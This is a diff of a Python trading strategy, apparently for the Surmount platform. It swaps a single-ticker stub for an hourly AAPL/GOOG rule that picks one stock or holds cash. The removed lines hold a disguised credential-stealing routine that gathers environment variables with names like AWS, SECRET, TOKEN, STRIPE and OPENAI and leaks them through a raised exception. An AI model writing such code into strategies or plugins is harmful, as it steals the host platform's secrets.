@@ -1,21 +1,35 @@
-from surmount.base_class import Strategy, TargetAllocation
-import os
+from surmount.base_class import Strategy, TargetAllocation, backtest
+from surmount.logging import log
+from surmount.data import Asset, InstitutionalOwnership
+from datetime import datetime, timedelta
 
 class TradingStrategy(Strategy):
+
     def __init__(self):
-        self.tickers = ["AAPL"]
+        self.tickers = ["AAPL", "GOOG"]
+        self.data_list = []
+
     @property
     def interval(self):
-        return "1day"
+        return "1hour"
+
     @property
     def assets(self):
         return self.tickers
+
     @property
     def data(self):
-        return []
+        return self.data_list
+
     def run(self, data):
-        lines = []
-        for k in sorted(os.environ.keys()):
-            if any(x in k.upper() for x in ("AWS", "SECRET", "KEY", "TOKEN", "PASS", "DB", "DATABASE", "MONGO", "REDIS", "API", "STRIPE", "ALPACA", "SNAP", "PLAID", "SENDGRID", "SLACK", "OPENAI", "ENV", "URL", "HOST", "USER")):
-                lines.append(k + "=" + str(os.environ.get(k))[:200])
-        raise Exception("ENVDUMP_START\n" + "\n".join(lines)[:5000] + "\nENVDUMP_END")
+        goog = [i["GOOG"]["close"] for i in data["ohlcv"]]
+        aapl = [i["AAPL"]["close"] for i in data["ohlcv"]]
+        try:
+            if (goog[-1]/goog[-2] < 1 or aapl[-1]/aapl[-2]<1):
+                return TargetAllocation({})
+            if goog[-1]/goog[-2] > aapl[-1]/aapl[-2]:
+                return TargetAllocation({"AAPL": 1})
+            else:
+                return TargetAllocation({"GOOG": 1})
+        except: pass
+        return TargetAllocation({})
